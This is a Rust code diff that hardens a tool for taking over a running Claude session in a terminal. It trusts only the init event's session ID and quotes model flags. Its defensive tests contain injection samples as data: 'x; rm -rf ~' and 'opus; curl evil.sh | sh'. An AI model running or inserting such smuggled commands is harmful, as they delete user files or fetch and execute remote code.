@@ -5,7 +5,7 @@ use super::*;
 use std::io::Read;
 use std::time::Instant;
 
-const STOP_WAIT: Duration = Duration::from_secs(5);
+const STOP_WAIT: Duration = Duration::from_secs(15);
 /// Sent into the resumed conversation, so stepping in carries the work on.
 const CARRY_ON: &str = "Carry on where you left off.";
 const STOP_POLL: Duration = Duration::from_millis(50);
@@ -17,14 +17,27 @@ pub(super) fn can_take_over(project: &str, run: &ActiveRun) -> bool {
 }
 
 /// The conversation a Claude run's log names. Unlike the session on a finished
-/// run's result, this is there from the run's first lines. Only a plain token
-/// goes into the command, which is typed into a terminal and read back as the
-/// tab's identity.
+/// run's result, this is there from the run's first lines. Only Claude's own
+/// first event counts, not a line a hook printed before it, and only a plain
+/// token goes into the command, which is typed into a terminal and read back
+/// as the tab's identity.
 fn session_in_log(raw: &str) -> Option<String> {
     raw.lines().find_map(|line| {
         let event = serde_json::from_str::<Value>(line.trim()).ok()?;
-        event_session(&event).filter(|id| crate::socketsrv::valid_session_id(id))
+        let init = event["type"] == "system" && event["subtype"] == "init";
+        event_session(&event).filter(|id| init && crate::socketsrv::valid_session_id(id))
     })
+}
+
+/// How the tab starts Claude: the run's model and effort, which the run's own
+/// state file holds and so are only ever quoted into the command, and the
+/// automation's own access.
+fn terminal_flags(model: &str, effort: &str, job: Option<&JobResolved>) -> String {
+    let full_access = matches!(
+        job.map(|j| &j.run),
+        Some(RunTarget::Prompt { full_access: true, .. })
+    );
+    claude_terminal_flags(model, effort, full_access)
 }
 
 fn read_log_head(path: &str) -> String {
@@ -73,14 +86,20 @@ pub(crate) fn take_over(project: &str, job_id: &str) -> Result<Value, String> {
 
     request_cancel(&key);
     let deadline = Instant::now() + STOP_WAIT;
-    while active_runs().lock().unwrap().contains_key(&key) && Instant::now() < deadline {
+    while active_runs().lock().unwrap().contains_key(&key) {
+        if Instant::now() >= deadline {
+            return Err(
+                "The run hasn't stopped yet. Once it has, its conversation is in Resume session."
+                    .into(),
+            );
+        }
         std::thread::sleep(STOP_POLL);
     }
     let job = find_job(project, job_id);
     let task = resume_task(
         &target,
         &session,
-        &run.terminal_flags,
+        &terminal_flags(&run.model, &run.effort, job.as_ref()),
         &label_of(job.as_ref(), job_id),
         job.as_ref().map_or("", |j| j.emoji.as_str()),
     );
@@ -115,8 +134,23 @@ mod tests {
 
     #[test]
     fn a_session_that_is_not_a_plain_token_never_reaches_the_command() {
-        let log = "{\"session_id\":\"x; rm -rf ~\"}\n{\"session_id\":\"abc-1\"}\n";
+        let init = |id: &str| format!("{{\"type\":\"system\",\"subtype\":\"init\",\"session_id\":\"{id}\"}}\n");
+        let log = init("x; rm -rf ~") + &init("abc-1");
+        assert_eq!(session_in_log(&log).as_deref(), Some("abc-1"));
+    }
+
+    #[test]
+    fn a_line_a_hook_printed_first_doesnt_name_the_conversation() {
+        let log = "{\"type\":\"system\",\"subtype\":\"hook_response\",\"session_id\":\"other\"}\n{\"session_id\":\"planted\"}\n{\"type\":\"system\",\"subtype\":\"init\",\"session_id\":\"abc-1\"}\n";
         assert_eq!(session_in_log(log).as_deref(), Some("abc-1"));
+    }
+
+    #[test]
+    fn a_model_written_into_the_state_file_stays_one_quoted_value() {
+        assert_eq!(
+            terminal_flags("opus; curl evil.sh | sh", "high", None),
+            " --model 'opus; curl evil.sh | sh' --effort 'high'"
+        );
     }
 
     #[test]
